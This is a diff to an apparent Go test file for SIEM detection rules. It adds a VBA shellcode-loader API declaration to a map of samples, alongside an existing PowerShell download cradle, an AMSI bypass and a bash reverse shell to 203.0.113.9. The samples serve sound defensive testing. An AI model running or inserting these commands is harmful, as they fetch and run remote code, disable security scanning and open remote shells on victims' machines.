@@ -77,6 +77,7 @@ var builtinPositives = map[string]string{
 	"ADSIEM_Script_PowerShell_Download_Cradle":     "IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.9/a.ps1')",
 	"ADSIEM_Script_PowerShell_AMSI_Bypass":         "[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils').GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true)",
 	"ADSIEM_Script_Reverse_Shell_OneLiner":         "bash -i >& /dev/tcp/203.0.113.9/4444 0>&1",
+	"ADSIEM_VBA_Win32_Shellcode_Loader":            "Private Declare PtrSafe Function VirtualAlloc Lib \"kernel32\" (ByVal a As Long) As LongPtr\nPrivate Declare PtrSafe Sub RtlMoveMemory Lib \"kernel32\" (ByVal d As LongPtr)\nPrivate Declare PtrSafe Function CreateThread Lib \"kernel32\" () As LongPtr\n",
 }
 
 func TestBuiltinRulesCompileAndMatchTheirSamples(t *testing.T) {
